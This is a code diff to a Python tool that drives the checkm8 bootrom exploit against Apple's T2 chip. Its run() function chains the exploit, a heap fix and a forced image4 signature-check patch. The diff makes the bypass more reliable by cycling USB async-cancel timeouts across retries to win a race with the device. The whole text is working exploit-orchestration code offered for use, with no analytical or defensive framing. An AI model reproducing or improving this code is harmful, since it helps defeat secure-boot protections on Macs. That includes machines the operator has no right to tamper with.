@@ -20,6 +20,7 @@ the decompiled `_wait_usb_handle(..., 0x5ac, 0x4141)` wait loop.
 signature-check patch written and read back; failures are retried, never
 silently skipped.
 """
+import os
 import time
 
 from . import checkm8
@@ -27,6 +28,7 @@ from . import dfu
 from . import sigcheck
 from . import t8012_heap_fix
 
+ASYNC_TIMEOUT_SWEEP = ('0.0001', '0.01', '0.1', '0.5', '1.0')
 T2_CPID = 0x8012
 APPLE_VID = 0x05AC
 DFU_PID = 0x1227
@@ -161,34 +163,50 @@ def ensure_sigcheck(progress=print, attempts=DEFAULT_ATTEMPTS):
     raise T2Error('image4 signature-check patch could not be applied: %s' % last)
 
 
-def run(progress=print, attempts=DEFAULT_ATTEMPTS, force=False, heap_fix=True):
+def run(progress=print, attempts=DEFAULT_ATTEMPTS, force=False, heap_fix=True,
+        async_timeout_sweep=True):
     """Forced T2 bypass: pwn (if needed) then ALWAYS apply + verify sigcheck.
 
     Retries the whole flow up to ``attempts`` times on failure. The return
     value's ``sigcheck`` is guaranteed to be ``patched == True``; otherwise
     T2Error is raised.
+
+    With ``async_timeout_sweep`` (default) each retry (when the caller did not
+    pin CHECKM9_T2_ASYNC_TIMEOUT_MS) uses a different pre-cancel wait from
+    ASYNC_TIMEOUT_SWEEP: the T2 0x800 async transfer's cancel races the device,
+    so trying more than the original 0.0001 ms gives additional chances.
     """
     last = None
-    for attempt in range(1, attempts + 1):
-        try:
-            first = pwn(progress=progress, force=force)
-            # t8012-DTS: ipwndfu -p for CPID 8012 calls t8012_heap_fix.fix_heap()
-            # immediately after checkm8.exploit().  We had only ported it.
-            if heap_fix:
-                try:
-                    progress('running T8012 heap fix ...')
-                    t8012_heap_fix.fix_heap()
-                    progress('T8012 heap fix done')
-                except (Exception, SystemExit) as exc:
-                    progress('T8012 heap fix failed (continuing): %s' % exc)
-            patch = ensure_sigcheck(progress=progress, attempts=1)
-            post_serial = _serial_or_none(timeout=10.0)
-            return {'pwn': first, 'sigcheck': patch, 'attempt': attempt,
-                    'post_serial': post_serial, 'forced': True}
-        except (T2Error, RuntimeError, OSError, AssertionError, SystemExit) as exc:
-            last = exc
-            progress('T2 bypass attempt %d/%d failed: %s'
-                     % (attempt, attempts, last))
-            if attempt < attempts:
-                time.sleep(0.2)
-    raise T2Error('T2 bypass failed after %d attempt(s): %s' % (attempts, last))
+    prev_async = os.environ.get('CHECKM9_T2_ASYNC_TIMEOUT_MS')
+    try:
+        for attempt in range(1, attempts + 1):
+            if async_timeout_sweep and prev_async is None:
+                os.environ['CHECKM9_T2_ASYNC_TIMEOUT_MS'] = \
+                    ASYNC_TIMEOUT_SWEEP[(attempt - 1) % len(ASYNC_TIMEOUT_SWEEP)]
+            try:
+                first = pwn(progress=progress, force=force)
+                # t8012-DTS: ipwndfu -p for CPID 8012 calls t8012_heap_fix.fix_heap()
+                # immediately after checkm8.exploit().
+                if heap_fix:
+                    try:
+                        progress('running T8012 heap fix ...')
+                        t8012_heap_fix.fix_heap()
+                        progress('T8012 heap fix done')
+                    except (Exception, SystemExit) as exc:
+                        progress('T8012 heap fix failed (continuing): %s' % exc)
+                patch = ensure_sigcheck(progress=progress, attempts=1)
+                post_serial = _serial_or_none(timeout=10.0)
+                return {'pwn': first, 'sigcheck': patch, 'attempt': attempt,
+                        'post_serial': post_serial, 'forced': True}
+            except (T2Error, RuntimeError, OSError, AssertionError, SystemExit) as exc:
+                last = exc
+                progress('T2 bypass attempt %d/%d failed: %s'
+                         % (attempt, attempts, last))
+                if attempt < attempts:
+                    time.sleep(0.2)
+        raise T2Error('T2 bypass failed after %d attempt(s): %s' % (attempts, last))
+    finally:
+        if prev_async is None:
+            os.environ.pop('CHECKM9_T2_ASYNC_TIMEOUT_MS', None)
+        else:
+            os.environ['CHECKM9_T2_ASYNC_TIMEOUT_MS'] = prev_async
